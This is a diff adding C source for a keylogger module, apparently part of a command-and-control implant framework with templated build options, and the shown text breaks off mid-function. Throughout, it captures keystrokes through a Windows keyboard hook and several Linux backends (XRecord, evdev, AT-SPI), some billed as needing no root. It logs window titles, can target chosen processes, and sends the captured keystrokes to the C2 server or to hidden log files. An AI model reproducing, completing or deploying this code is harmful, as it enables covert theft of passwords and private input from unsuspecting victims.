@@ -1,0 +1,1096 @@
+#include "mod_keylogger.h"
+#include "c2_cmd.h"
+
+#ifdef _WIN32
+#include <winsock2.h>
+#include <windows.h>
+#else
+#include <unistd.h>
+#include <fcntl.h>
+#include <dirent.h>
+#include <linux/input.h>
+#include <sys/stat.h>
+#include <pthread.h>
+#endif
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <time.h>
+
+{% if mod.exfil_method == "c2" or mod.exfil_method is not defined %}
+#include "c2_exfil.h"
+{% endif %}
+
+#define KEYBUF_SZ     {{ mod.flush_threshold | default(512) }}
+#define FLUSH_SECS    {{ mod.flush_interval | default(5) }}
+
+static char  keybuf[KEYBUF_SZ + 512];
+static int   keybuf_pos  = 0;
+static int   kl_running  = 0;
+static time_t kl_last_flush = 0;
+
+#ifdef _WIN32
+static HHOOK g_kbhook    = NULL;
+static int   g_dead_pending = 0;
+#else
+/* declared here so mod_keylogger_cleanup can reference them before the
+   full Linux implementation block that appears later in this file */
+static int              g_kl_active_backend  = 0; /* 0=none 1=xrecord 2=evdev 3=atspi 4=ldpreload */
+static int              g_kl_evfd            = -1;
+static pthread_t        g_kl_thread;
+static volatile int     g_kl_thread_running  = 0;
+static void kl_stop_xrecord(void);
+static void kl_stop_atspi(void);
+static void kl_stop_ldpreload(void);
+#endif
+
+int mod_keylogger_init(void) {
+    keybuf_pos    = 0;
+    kl_running    = 0;   
+    kl_last_flush = time(NULL);
+    return 0;
+}
+
+void mod_keylogger_cleanup(void) {
+    kl_running = 0;
+#ifdef _WIN32
+    if (g_kbhook) { UnhookWindowsHookEx(g_kbhook); g_kbhook = NULL; }
+#else
+    if (g_kl_active_backend == 1) {
+        kl_stop_xrecord();
+    } else if (g_kl_active_backend == 2) {
+        g_kl_thread_running = 0;
+        if (g_kl_evfd >= 0) { close(g_kl_evfd); g_kl_evfd = -1; }
+    } else if (g_kl_active_backend == 3) {
+        kl_stop_atspi();
+    } else if (g_kl_active_backend == 4) {
+        kl_stop_ldpreload();
+    }
+    g_kl_active_backend = 0;
+#endif
+}
+
+#ifdef _WIN32
+
+static void kl_append(const char *s, int len) {
+    if (!s || len <= 0) return;
+    int room = (int)sizeof(keybuf) - keybuf_pos - 1;
+    if (room <= 0) return;
+    if (len > room) len = room;
+    memcpy(keybuf + keybuf_pos, s, len);
+    keybuf_pos += len;
+    keybuf[keybuf_pos] = '\0';
+}
+
+static void kl_appends(const char *s) { kl_append(s, (int)strlen(s)); }
+
+static void translate_key(KBDLLHOOKSTRUCT *kb, int shift, int ctrl, int alt, int caps) {
+    int vk = (int)kb->vkCode;
+
+    switch (vk) {
+        case VK_RETURN:   kl_appends("[RET]\n"); return;
+        case VK_BACK:     kl_appends("[BS]");    return;
+        case VK_TAB:      kl_appends("[TAB]");   return;
+        case VK_ESCAPE:   kl_appends("[ESC]");   return;
+        case VK_DELETE:   kl_appends("[DEL]");   return;
+        case VK_SPACE:    kl_appends(" ");       return;
+        case VK_LEFT:     kl_appends("[←]");     return;
+        case VK_RIGHT:    kl_appends("[→]");     return;
+        case VK_UP:       kl_appends("[↑]");     return;
+        case VK_DOWN:     kl_appends("[↓]");     return;
+        case VK_HOME:     kl_appends("[HOME]");  return;
+        case VK_END:      kl_appends("[END]");   return;
+        case VK_PRIOR:    kl_appends("[PGUP]");  return;
+        case VK_NEXT:     kl_appends("[PGDN]");  return;
+        case VK_INSERT:   kl_appends("[INS]");   return;
+        case VK_LWIN:
+        case VK_RWIN:     kl_appends("[WIN]");   return;
+        case VK_APPS:     kl_appends("[MENU]");  return;
+        case VK_SNAPSHOT: kl_appends("[PRTSC]"); return;
+        case VK_PAUSE:    kl_appends("[PAUSE]"); return;
+        case VK_CAPITAL:  kl_appends("[CAPS]");  return;
+        case VK_NUMLOCK:  kl_appends("[NUM]");   return;
+        case VK_SCROLL:   kl_appends("[SCRL]");  return;
+
+        case VK_F1:  case VK_F2:  case VK_F3:  case VK_F4:
+        case VK_F5:  case VK_F6:  case VK_F7:  case VK_F8:
+        case VK_F9:  case VK_F10: case VK_F11: case VK_F12:
+        case VK_F13: case VK_F14: case VK_F15: case VK_F16:
+        case VK_F17: case VK_F18: case VK_F19: case VK_F20:
+        case VK_F21: case VK_F22: case VK_F23: case VK_F24: {
+            char fn[8]; snprintf(fn, sizeof(fn), "[F%d]", vk - VK_F1 + 1);
+            kl_appends(fn); return;
+        }
+
+        case VK_VOLUME_MUTE:      kl_appends("[MUTE]"); return;
+        case VK_VOLUME_DOWN:      kl_appends("[VOL-]"); return;
+        case VK_VOLUME_UP:        kl_appends("[VOL+]"); return;
+        case VK_MEDIA_NEXT_TRACK: kl_appends("[NEXT]"); return;
+        case VK_MEDIA_PREV_TRACK: kl_appends("[PREV]"); return;
+        case VK_MEDIA_PLAY_PAUSE: kl_appends("[PLAY]"); return;
+        case VK_MEDIA_STOP:       kl_appends("[STOP]"); return;
+        case VK_BROWSER_BACK:     kl_appends("[BWD]");  return;
+        case VK_BROWSER_FORWARD:  kl_appends("[FWD]");  return;
+
+        case VK_SHIFT: case VK_LSHIFT:   case VK_RSHIFT:
+        case VK_CONTROL: case VK_LCONTROL: case VK_RCONTROL:
+        case VK_MENU:  case VK_LMENU:   case VK_RMENU:
+            return;
+    }
+
+    int is_altgr = ctrl && (GetAsyncKeyState(VK_RMENU) & 0x8000);
+    if (ctrl && !is_altgr) {
+        char kn[16] = {0};
+        if (vk >= 'A' && vk <= 'Z') snprintf(kn, sizeof(kn), "%c", vk);
+        else if (vk >= '0' && vk <= '9') snprintf(kn, sizeof(kn), "%c", vk);
+        else {
+            switch (vk) {
+                case VK_OEM_1:      strcpy(kn, ";"); break;
+                case VK_OEM_PLUS:   strcpy(kn, "="); break;
+                case VK_OEM_COMMA:  strcpy(kn, ","); break;
+                case VK_OEM_MINUS:  strcpy(kn, "-"); break;
+                case VK_OEM_PERIOD: strcpy(kn, "."); break;
+                case VK_OEM_2:      strcpy(kn, "/"); break;
+                default: snprintf(kn, sizeof(kn), "0x%02X", vk); break;
+            }
+        }
+        if (alt) {
+            char combo[32]; snprintf(combo, sizeof(combo), "[CTRL+ALT+%s]", kn);
+            kl_appends(combo);
+        } else {
+            char combo[32]; snprintf(combo, sizeof(combo), "[CTRL+%s]", kn);
+            kl_appends(combo);
+        }
+        return;
+    }
+    if (alt && !is_altgr && vk >= 0x20) {
+        char kn[16] = {0};
+        if (vk >= 'A' && vk <= 'Z') snprintf(kn, sizeof(kn), "%c", vk);
+        else snprintf(kn, sizeof(kn), "0x%02X", vk);
+        char combo[32]; snprintf(combo, sizeof(combo), "[ALT+%s]", kn);
+        kl_appends(combo);
+        return;
+    }
+
+    BYTE ks[256];
+    memset(ks, 0, sizeof(ks));
+
+    if (shift) { ks[VK_SHIFT] = 0x80; }
+    if (caps)  { ks[VK_CAPITAL] = 0x01; }
+    if (ctrl)  { ks[VK_CONTROL] = 0x80; ks[VK_LCONTROL] = 0x80; }
+    if (alt)   { ks[VK_MENU] = 0x80; }
+
+    if (is_altgr) {
+        ks[VK_CONTROL] = 0x80;
+        ks[VK_LCONTROL] = 0x80;
+        ks[VK_MENU] = 0x80;
+        ks[VK_RMENU] = 0x80;
+    }
+
+    HWND fgWnd = GetForegroundWindow();
+    DWORD fgTid = fgWnd ? GetWindowThreadProcessId(fgWnd, NULL) : 0;
+    HKL hkl = GetKeyboardLayout(fgTid);
+
+    WCHAR wbuf[8] = {0};
+
+    int ret = ToUnicodeEx((UINT)vk, kb->scanCode, ks, wbuf, 8, 4, hkl);
+
+    if (ret > 0) {
+        g_dead_pending = 0;
+
+        char utf8[16] = {0};
+        int n = WideCharToMultiByte(CP_UTF8, 0, wbuf, ret, utf8, sizeof(utf8) - 1, NULL, NULL);
+        if (n > 0) {
+            utf8[n] = '\0';
+            kl_appends(utf8);
+        }
+        return;
+    }
+
+    if (ret < 0) {
+
+        WCHAR dead[4] = {0};
+        int r2 = ToUnicodeEx((UINT)vk, kb->scanCode, ks, dead, 4, 0, hkl);
+        if (r2 < 0) {
+
+            char utf8[8] = {0};
+            int n = WideCharToMultiByte(CP_UTF8, 0, dead, 1, utf8, sizeof(utf8) - 1, NULL, NULL);
+            if (n > 0) { utf8[n] = '\0'; kl_appends(utf8); }
+
+            ToUnicodeEx(VK_SPACE, 0x39, ks, dead, 4, 0, hkl);
+        }
+        g_dead_pending = 1;
+        return;
+    }
+
+    char hex[8]; snprintf(hex, sizeof(hex), "[%02X]", vk);
+    kl_appends(hex);
+}
+
+static void flush_keylog(void) {
+    if (keybuf_pos <= 0) return;
+{% if mod.exfil_method == "c2" or mod.exfil_method is not defined %}
+    c2_exfil("KEYLOG", keybuf, keybuf_pos);
+{% elif mod.exfil_method == "file" %}
+    FILE *f = fopen("{{ mod.log_path | default('%TEMP%\\kl.log') }}", "ab");
+    if (f) { fwrite(keybuf, 1, keybuf_pos, f); fclose(f); }
+{% endif %}
+    keybuf_pos    = 0;
+    kl_last_flush = time(NULL);
+}
+
+static void log_window_title(void) {
+    HWND hwnd = GetForegroundWindow();
+    if (!hwnd) return;
+
+    WCHAR wtitle[256] = {0};
+    GetWindowTextW(hwnd, wtitle, 256);
+    if (!wtitle[0]) return;
+
+    char title[512] = {0};
+    WideCharToMultiByte(CP_UTF8, 0, wtitle, -1, title, sizeof(title) - 1, NULL, NULL);
+    if (!title[0]) return;
+
+    static char last_title[512] = {0};
+    if (strcmp(title, last_title) == 0) return;
+    strncpy(last_title, title, sizeof(last_title) - 1);
+
+    time_t now = time(NULL);
+    struct tm *t = localtime(&now);
+    char marker[768];
+    snprintf(marker, sizeof(marker), "\n@@WINDOW|%04d-%02d-%02d %02d:%02d:%02d|%s@@\n",
+        t->tm_year + 1900, t->tm_mon + 1, t->tm_mday,
+        t->tm_hour, t->tm_min, t->tm_sec, title);
+    kl_appends(marker);
+}
+
+{% if mod.filter_processes is defined and mod.filter_processes %}
+static const char *kl_filter_procs[] = {
+{% for proc in mod.filter_processes %}
+    "{{ proc }}",
+{% endfor %}
+    NULL
+};
+
+static int kl_check_filter(void) {
+    HWND fg = GetForegroundWindow();
+    if (!fg) return 0;
+    DWORD pid = 0;
+    GetWindowThreadProcessId(fg, &pid);
+    if (!pid) return 0;
+    HANDLE hProc = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, FALSE, pid);
+    if (!hProc) return 0;
+    char exepath[MAX_PATH] = {0};
+    DWORD sz = MAX_PATH;
+    QueryFullProcessImageNameA(hProc, 0, exepath, &sz);
+    CloseHandle(hProc);
+    if (!exepath[0]) return 0;
+    const char *exename = strrchr(exepath, '\\');
+    exename = exename ? exename + 1 : exepath;
+    for (int i = 0; kl_filter_procs[i]; i++) {
+        if (_stricmp(exename, kl_filter_procs[i]) == 0) return 1;
+    }
+    return 0;
+}
+{% endif %}
+
+static LRESULT CALLBACK KbProc(int nCode, WPARAM wParam, LPARAM lParam) {
+    if (nCode == HC_ACTION &&
+        (wParam == WM_KEYDOWN || wParam == WM_SYSKEYDOWN))
+    {
+        KBDLLHOOKSTRUCT *kb = (KBDLLHOOKSTRUCT *)lParam;
+
+        if (kb->flags & LLKHF_INJECTED) goto next;
+
+{% if mod.filter_processes is defined and mod.filter_processes %}
+        if (!kl_check_filter()) goto next;
+{% endif %}
+
+        int shift = (GetAsyncKeyState(VK_SHIFT)   & 0x8000) ? 1 : 0;
+        int ctrl  = (GetAsyncKeyState(VK_CONTROL) & 0x8000) ? 1 : 0;
+        int alt   = (GetAsyncKeyState(VK_MENU)    & 0x8000) ? 1 : 0;
+        int caps  = (GetKeyState(VK_CAPITAL)       & 0x0001) ? 1 : 0;
+
+        translate_key(kb, shift, ctrl, alt, caps);
+
+        if (keybuf_pos >= KEYBUF_SZ)
+            flush_keylog();
+    }
+next:
+    return CallNextHookEx(NULL, nCode, wParam, lParam);
+}
+
+#endif
+
+#ifndef _WIN32
+
+#include <dlfcn.h>
+#include <sys/ioctl.h>
+
+/* ── backend selection (compile-time choice from build options) ── */
+{% if mod.linux_backend | default('auto') == 'evdev' %}
+#define KL_BACKEND_PREF 2  /* evdev only */
+{% elif mod.linux_backend | default('auto') == 'xrecord' %}
+#define KL_BACKEND_PREF 1  /* XRecord only */
+{% else %}
+#define KL_BACKEND_PREF 0  /* auto: try XRecord first, fall back to evdev */
+{% endif %}
+
+static const char *linux_keymap[] = {
+    NULL, "[ESC]", "1", "2", "3", "4", "5", "6", "7", "8", "9", "0",
+    "-", "=", "[BS]", "[TAB]",
+    "q", "w", "e", "r", "t", "y", "u", "i", "o", "p", "[", "]", "[RET]",
+    "[LCTRL]",
+    "a", "s", "d", "f", "g", "h", "j", "k", "l", ";", "'", "`",
+    "[LSHIFT]", "\\",
+    "z", "x", "c", "v", "b", "n", "m", ",", ".", "/",
+    "[RSHIFT]", "*", "[LALT]", " ", "[CAPS]",
+    "[F1]", "[F2]", "[F3]", "[F4]", "[F5]",
+    "[F6]", "[F7]", "[F8]", "[F9]", "[F10]",
+    "[NUM]", "[SCRL]",
+    "7", "8", "9", "-", "4", "5", "6", "+", "1", "2", "3", "0", ".",
+    NULL, NULL, NULL,
+    "[F11]", "[F12]"
+};
+
+static const char *linux_keymap_shift[] = {
+    NULL, "[ESC]", "!", "@", "#", "$", "%", "^", "&", "*", "(", ")",
+    "_", "+", "[BS]", "[TAB]",
+    "Q", "W", "E", "R", "T", "Y", "U", "I", "O", "P", "{", "}", "[RET]",
+    "[LCTRL]",
+    "A", "S", "D", "F", "G", "H", "J", "K", "L", ":", "\"", "~",
+    "[LSHIFT]", "|",
+    "Z", "X", "C", "V", "B", "N", "M", "<", ">", "?",
+    "[RSHIFT]", "*", "[LALT]", " ", "[CAPS]",
+    "[F1]", "[F2]", "[F3]", "[F4]", "[F5]",
+    "[F6]", "[F7]", "[F8]", "[F9]", "[F10]",
+    "[NUM]", "[SCRL]",
+    "7", "8", "9", "-", "4", "5", "6", "+", "1", "2", "3", "0", ".",
+    NULL, NULL, NULL,
+    "[F11]", "[F12]"
+};
+
+#define LINUX_KEYMAP_SZ (sizeof(linux_keymap) / sizeof(linux_keymap[0]))
+
+/* ═══════════════════════════════════════════════════════
+ * X11 XRecord backend — userspace keylogging, no root
+ * Uses dlopen so the binary runs without libX11 installed.
+ * Struct field offsets verified on x86_64 glibc:
+ *   XRecordInterceptData: category@24, data@32, data_len@40
+ *   XRecordRange: device_events.first@18, .last@19
+ * ═══════════════════════════════════════════════════════ */
+#define KL_XRec_FROM_SERVER     4
+#define KL_X11_KeyPress         2
+#define KL_X11_ShiftMask     0x01
+#define KL_X11_LockMask      0x02   /* CapsLock */
+/* XRecordAllClients = 0xFFFFFFFE as XID (unsigned long) */
+#define KL_XRec_ALL_CLIENTS  ((unsigned long)0xFFFFFFFEU)
+
+/* byte offsets inside XRecordInterceptData (64-bit) */
+#define KL_IDATA_CATEGORY    24
+#define KL_IDATA_DATA        32
+#define KL_IDATA_DATA_LEN    40
+/* byte offsets inside XRecordRange */
+#define KL_RANGE_DEV_FIRST   18
+#define KL_RANGE_DEV_LAST    19
+
+static void *g_kl_libx11  = NULL;
+static void *g_kl_libxtst = NULL;
+
+typedef void* (*kl_XOpenDisplay_fn)(const char*);
+typedef int   (*kl_XCloseDisplay_fn)(void*);
+typedef int   (*kl_XSync_fn)(void*, int);
+typedef void  (*kl_XFree_fn)(void*);
+typedef void* (*kl_XRecordAllocRange_fn)(void);
+typedef unsigned long (*kl_XRecordCreateContext_fn)(void*, int, unsigned long*, int, void**, int);
+typedef int   (*kl_XRecordEnableContext_fn)(void*, unsigned long,
+                   void (*)(void*, void*), void*);
+typedef int   (*kl_XRecordDisableContext_fn)(void*, unsigned long);
+typedef int   (*kl_XRecordFreeContext_fn)(void*, unsigned long);
+
+static kl_XOpenDisplay_fn          kl_XOpenDisplay;
+static kl_XCloseDisplay_fn         kl_XCloseDisplay;
+static kl_XSync_fn                 kl_XSync;
+static kl_XFree_fn                 kl_XFree;
+static kl_XRecordAllocRange_fn     kl_XRecordAllocRange;
+static kl_XRecordCreateContext_fn  kl_XRecordCreateContext;
+static kl_XRecordEnableContext_fn  kl_XRecordEnableContext;
+static kl_XRecordDisableContext_fn kl_XRecordDisableContext;
+static kl_XRecordFreeContext_fn    kl_XRecordFreeContext;
+
+static void *g_xrec_data_dpy = NULL;   /* used by blocking XRecordEnableContext */
+static void *g_xrec_ctrl_dpy = NULL;   /* used by XRecordDisableContext */
+static unsigned long g_xrec_ctx = 0;
+
+static void kl_xrecord_cb(void *closure, void *raw) {
+    (void)closure;
+    int category = *(int *)((char *)raw + KL_IDATA_CATEGORY);
+    if (category != KL_XRec_FROM_SERVER) return;
+
+    int   data_len = *(int *)((char *)raw + KL_IDATA_DATA_LEN);
+    unsigned char *data = *(unsigned char **)((char *)raw + KL_IDATA_DATA);
+    if (!data || data_len < 8) return;   /* 8 CARD32s = 32 bytes */
+
+    if (data[0] != KL_X11_KeyPress) return;
+
+    unsigned int x11_kc = data[1];
+    if (x11_kc < 8) return;
+    unsigned int ev_code = x11_kc - 8u;  /* X11 keycode = evdev keycode + 8 */
+
+    unsigned int state = (unsigned int)data[28] | ((unsigned int)data[29] << 8);
+    int shifted = (state & KL_X11_ShiftMask) ? 1 : 0;
+    int locked  = (state & KL_X11_LockMask)  ? 1 : 0;
+
+    const char *k = NULL;
+    if (ev_code < LINUX_KEYMAP_SZ) {
+        /* CapsLock inverts shift for single-char alphabetic keys only */
+        const char *base = linux_keymap[ev_code];
+        int is_alpha = (base && base[1] == '\0' && base[0] >= 'a' && base[0] <= 'z');
+        int eff = is_alpha ? (shifted ^ locked) : shifted;
+        k = eff ? linux_keymap_shift[ev_code] : linux_keymap[ev_code];
+    }
+
+    if (k) {
+        int room = (int)sizeof(keybuf) - keybuf_pos - 1;
+        int len  = (int)strlen(k);
+        if (room > 0 && len > 0) {
+            if (len > room) len = room;
+            memcpy(keybuf + keybuf_pos, k, len);
+            keybuf_pos += len;
+            keybuf[keybuf_pos] = '\0';
+        }
+    } else if (ev_code > 0) {
+        char hex[8];
+        int hl = snprintf(hex, sizeof(hex), "[%02X]", ev_code);
+        int room = (int)sizeof(keybuf) - keybuf_pos - 1;
+        if (room >= hl) {
+            memcpy(keybuf + keybuf_pos, hex, hl);
+            keybuf_pos += hl;
+            keybuf[keybuf_pos] = '\0';
+        }
+    }
+}
+
+static void *kl_xrecord_thread_fn(void *arg) {
+    (void)arg;
+    /* blocks until XRecordDisableContext is called on ctrl_dpy */
+    kl_XRecordEnableContext(g_xrec_data_dpy, g_xrec_ctx, kl_xrecord_cb, NULL);
+    return NULL;
+}
+
+typedef int (*kl_XSetErrorHandler_fn)(int (*)(void*, void*));
+static kl_XSetErrorHandler_fn kl_XSetErrorHandler = NULL;
+static volatile int g_kl_xr_err = 0;
+static int kl_xr_err_cb(void *d, void *e) { (void)d; (void)e; g_kl_xr_err = 1; return 0; }
+
+static int kl_try_xrecord(void) {
+#if KL_BACKEND_PREF == 2
+    return -1;  /* evdev-only build */
+#else
+    const char *dpy_env = getenv("DISPLAY");
+    if (!dpy_env || !dpy_env[0]) return -1;
+
+    g_kl_libx11  = dlopen("libX11.so.6",  RTLD_LAZY | RTLD_LOCAL);
+    g_kl_libxtst = dlopen("libXtst.so.6", RTLD_LAZY | RTLD_LOCAL);
+    if (!g_kl_libx11 || !g_kl_libxtst) goto fail;
+
+    kl_XOpenDisplay          = (kl_XOpenDisplay_fn)         dlsym(g_kl_libx11,  "XOpenDisplay");
+    kl_XCloseDisplay         = (kl_XCloseDisplay_fn)        dlsym(g_kl_libx11,  "XCloseDisplay");
+    kl_XSync                 = (kl_XSync_fn)                dlsym(g_kl_libx11,  "XSync");
+    kl_XFree                 = (kl_XFree_fn)                dlsym(g_kl_libx11,  "XFree");
+    kl_XRecordAllocRange     = (kl_XRecordAllocRange_fn)    dlsym(g_kl_libxtst, "XRecordAllocRange");
+    kl_XRecordCreateContext  = (kl_XRecordCreateContext_fn) dlsym(g_kl_libxtst, "XRecordCreateContext");
+    kl_XRecordEnableContext  = (kl_XRecordEnableContext_fn) dlsym(g_kl_libxtst, "XRecordEnableContext");
+    kl_XRecordDisableContext = (kl_XRecordDisableContext_fn)dlsym(g_kl_libxtst, "XRecordDisableContext");
+    kl_XRecordFreeContext    = (kl_XRecordFreeContext_fn)   dlsym(g_kl_libxtst, "XRecordFreeContext");
+
+    kl_XSetErrorHandler = (kl_XSetErrorHandler_fn)dlsym(g_kl_libx11, "XSetErrorHandler");
+
+    if (!kl_XOpenDisplay || !kl_XRecordAllocRange ||
+        !kl_XRecordCreateContext || !kl_XRecordEnableContext ||
+        !kl_XRecordDisableContext || !kl_XRecordFreeContext) goto fail;
+
+    g_kl_xr_err = 0;
+    if (kl_XSetErrorHandler) kl_XSetErrorHandler(kl_xr_err_cb);
+
+    /* two connections: data_dpy blocked in XRecordEnableContext,
+       ctrl_dpy used to call XRecordDisableContext from another thread */
+    g_xrec_data_dpy = kl_XOpenDisplay(dpy_env);
+    g_xrec_ctrl_dpy = kl_XOpenDisplay(dpy_env);
+    if (!g_xrec_data_dpy || !g_xrec_ctrl_dpy) goto fail;
+
+    void *range = kl_XRecordAllocRange();
+    if (!range) goto fail;
+
+    /* device_events: first = KeyPress(2), last = KeyPress(2) */
+    ((unsigned char *)range)[KL_RANGE_DEV_FIRST] = KL_X11_KeyPress;
+    ((unsigned char *)range)[KL_RANGE_DEV_LAST]  = KL_X11_KeyPress;
+
+    unsigned long all_clients = KL_XRec_ALL_CLIENTS;
+    void *rp = range;
+    g_xrec_ctx = kl_XRecordCreateContext(g_xrec_data_dpy, 0,
+                                          &all_clients, 1, &rp, 1);
+    kl_XFree(range);
+    if (!g_xrec_ctx) goto fail;
+
+    kl_XSync(g_xrec_data_dpy, 0);
+    if (g_kl_xr_err) goto fail;
+
+    g_kl_thread_running = 1;
+    if (pthread_create(&g_kl_thread, NULL, kl_xrecord_thread_fn, NULL) != 0) {
+        g_kl_thread_running = 0;
+        goto fail;
+    }
+    return 0;
+
+fail:
+    if (g_xrec_ctx && g_xrec_ctrl_dpy)
+        kl_XRecordFreeContext(g_xrec_ctrl_dpy, g_xrec_ctx);
+    g_xrec_ctx = 0;
+    if (g_xrec_data_dpy) { kl_XCloseDisplay(g_xrec_data_dpy); g_xrec_data_dpy = NULL; }
+    if (g_xrec_ctrl_dpy) { kl_XCloseDisplay(g_xrec_ctrl_dpy); g_xrec_ctrl_dpy = NULL; }
+    if (g_kl_libxtst) { dlclose(g_kl_libxtst); g_kl_libxtst = NULL; }
+    if (g_kl_libx11)  { dlclose(g_kl_libx11);  g_kl_libx11  = NULL; }
+    return -1;
+#endif
+}
+
+static void kl_stop_xrecord(void) {
+    if (!g_xrec_ctx || !g_xrec_ctrl_dpy) return;
+    kl_XRecordDisableContext(g_xrec_ctrl_dpy, g_xrec_ctx);
+    g_kl_thread_running = 0;
+    pthread_join(g_kl_thread, NULL);
+    kl_XRecordFreeContext(g_xrec_ctrl_dpy, g_xrec_ctx);
+    g_xrec_ctx = 0;
+    if (g_xrec_data_dpy) { kl_XCloseDisplay(g_xrec_data_dpy); g_xrec_data_dpy = NULL; }
+    if (g_xrec_ctrl_dpy) { kl_XCloseDisplay(g_xrec_ctrl_dpy); g_xrec_ctrl_dpy = NULL; }
+    if (g_kl_libxtst) { dlclose(g_kl_libxtst); g_kl_libxtst = NULL; }
+    if (g_kl_libx11)  { dlclose(g_kl_libx11);  g_kl_libx11  = NULL; }
+}
+
+static void kl_append_linux(const char *s, int len) {
+    if (!s || len <= 0) return;
+    int room = (int)sizeof(keybuf) - keybuf_pos - 1;
+    if (room <= 0) return;
+    if (len > room) len = room;
+    memcpy(keybuf + keybuf_pos, s, len);
+    keybuf_pos += len;
+    keybuf[keybuf_pos] = '\0';
+}
+
+static void kl_appends_linux(const char *s) {
+    kl_append_linux(s, (int)strlen(s));
+}
+
+static void linux_flush_keylog(void) {
+    if (keybuf_pos <= 0) return;
+{% if mod.exfil_method == "c2" or mod.exfil_method is not defined %}
+    c2_exfil("KEYLOG", keybuf, keybuf_pos);
+{% elif mod.exfil_method == "file" %}
+    FILE *f = fopen("{{ mod.log_path | default('/tmp/.kl.log') }}", "ab");
+    if (f) { fwrite(keybuf, 1, keybuf_pos, f); fclose(f); }
+{% endif %}
+    keybuf_pos    = 0;
+    kl_last_flush = time(NULL);
+}
+
+/* ═══════════════════════════════════════════════════════
+ * AT-SPI2 backend — accessibility bus keylogging
+ * No root required; works on both Wayland and X11.
+ * Uses dlopen(libatspi-2.0) — binary runs without it.
+ * AtspiDeviceEvent x86_64 offsets: type@0, hw_code@8,
+ *   event_string@24 (after 4B pad post-timestamp), is_text@32
+ * ═══════════════════════════════════════════════════════ */
+#define KL_ATSPI_KEY_PRESSED  1u   /* ATSPI_KEY_PRESSED_EVENT */
+#define KL_ATSPI_NOSYNC       0u   /* ATSPI_KEYLISTENER_NOSYNC */
+
+static void *g_kl_libatspi    = NULL;
+static void *g_kl_atspi_lstnr = NULL;
+
+typedef int  (*kl_fn_atspi_init)(void);
+typedef void*(*kl_fn_atspi_lstnr_new)(void *, void *, void *);
+typedef int  (*kl_fn_atspi_reg)(void *, void *, unsigned int,
+                                unsigned int, unsigned int, void **);
+typedef void (*kl_fn_atspi_main)(void);
+typedef void (*kl_fn_atspi_quit)(void);
+typedef int  (*kl_fn_atspi_dereg)(void *, void *, unsigned int,
+                                  unsigned int, void **);
+
+static kl_fn_atspi_main  kl_atspi_ev_main = NULL;
+static kl_fn_atspi_quit  kl_atspi_ev_quit = NULL;
+static kl_fn_atspi_reg   kl_atspi_reg_fn  = NULL;
+static kl_fn_atspi_dereg kl_atspi_dereg_fn = NULL;
+
+static void kl_atspi_cb(void *ev, void *ud) {
+    (void)ud;
+    if (!ev) return;
+    if (*(unsigned int *)((char *)ev + 0) != KL_ATSPI_KEY_PRESSED) return;
+    int   is_txt = *(int    *)((char *)ev + 32);
+    char *s      = *(char **)((char *)ev + 24);
+    if (!s || !s[0]) return;
+    if (is_txt) { kl_append_linux(s, (int)strlen(s)); return; }
+    /* named special keys */
+    if (!strcmp(s, "Return"))    { kl_appends_linux("[RET]\n"); return; }
+    if (!strcmp(s, "BackSpace")) { kl_appends_linux("[BS]");    return; }
+    if (!strcmp(s, "Tab"))       { kl_appends_linux("[TAB]");   return; }
+    if (!strcmp(s, "Escape"))    { kl_appends_linux("[ESC]");   return; }
+    if (!strcmp(s, "Delete"))    { kl_appends_linux("[DEL]");   return; }
+    if (!strcmp(s, "space"))     { kl_appends_linux(" ");       return; }
+}
+
+static void *kl_atspi_thread(void *a) { (void)a; kl_atspi_ev_main(); return NULL; }
+
+static int kl_try_atspi(void) {
+    /* atspi_init() registers GLib types that survive dlclose — only try once */
+    static int tried = 0;
+    if (tried) return -1;
+    tried = 1;
+
+    g_kl_libatspi = dlopen("libatspi.so.0", RTLD_LAZY | RTLD_LOCAL);
+    if (!g_kl_libatspi)
+        g_kl_libatspi = dlopen("libatspi-2.0.so.0", RTLD_LAZY | RTLD_LOCAL);
+    if (!g_kl_libatspi) return -1;
+
+    kl_fn_atspi_init     fn_init = (kl_fn_atspi_init)    dlsym(g_kl_libatspi, "atspi_init");
+    kl_fn_atspi_lstnr_new fn_new = (kl_fn_atspi_lstnr_new)dlsym(g_kl_libatspi, "atspi_device_listener_new");
+    kl_atspi_reg_fn   = (kl_fn_atspi_reg)  dlsym(g_kl_libatspi, "atspi_register_keystroke_listener");
+    kl_atspi_ev_main  = (kl_fn_atspi_main) dlsym(g_kl_libatspi, "atspi_event_main");
+    kl_atspi_ev_quit  = (kl_fn_atspi_quit) dlsym(g_kl_libatspi, "atspi_event_quit");
+    kl_atspi_dereg_fn = (kl_fn_atspi_dereg)dlsym(g_kl_libatspi, "atspi_deregister_keystroke_listener");
+
+    if (!fn_init || !fn_new || !kl_atspi_reg_fn || !kl_atspi_ev_main || !kl_atspi_ev_quit)
+        goto fail_predlopen;
+
+    fn_init();
+    /* after atspi_init(), GLib types are live — never dlclose on failure,
+       it leaves dangling registered types that crash on any subsequent call */
+
+    g_kl_atspi_lstnr = fn_new((void *)kl_atspi_cb, NULL, NULL);
+    if (!g_kl_atspi_lstnr) goto fail_postinit;
+
+    if (!kl_atspi_reg_fn(g_kl_atspi_lstnr, NULL, 0,
+                         KL_ATSPI_KEY_PRESSED, KL_ATSPI_NOSYNC, NULL))
+        goto fail_postinit;
+
+    g_kl_thread_running = 1;
+    if (pthread_create(&g_kl_thread, NULL, kl_atspi_thread, NULL) != 0) {
+        g_kl_thread_running = 0;
+        goto fail_postinit;
+    }
+    return 0;
+
+fail_postinit:
+    /* keep libatspi open — GLib types stay registered regardless of dlclose */
+    g_kl_atspi_lstnr  = NULL;
+    kl_atspi_ev_main  = NULL;
+    kl_atspi_ev_quit  = NULL;
+    kl_atspi_reg_fn   = NULL;
+    kl_atspi_dereg_fn = NULL;
+    return -1;
+
+fail_predlopen:
+    g_kl_atspi_lstnr  = NULL;
+    kl_atspi_ev_main  = NULL;
+    kl_atspi_ev_quit  = NULL;
+    kl_atspi_reg_fn   = NULL;
+    kl_atspi_dereg_fn = NULL;
+    if (g_kl_libatspi) { dlclose(g_kl_libatspi); g_kl_libatspi = NULL; }
+    return -1;
+}
+
+static void kl_stop_atspi(void) {
+    if (kl_atspi_ev_quit) kl_atspi_ev_quit();
+    g_kl_thread_running = 0;
+    pthread_join(g_kl_thread, NULL);
+    if (kl_atspi_dereg_fn && g_kl_atspi_lstnr)
+        kl_atspi_dereg_fn(g_kl_atspi_lstnr, NULL, 0, KL_ATSPI_KEY_PRESSED, NULL);
+    g_kl_atspi_lstnr  = NULL;
+    kl_atspi_ev_main  = NULL;
+    kl_atspi_ev_quit  = NULL;
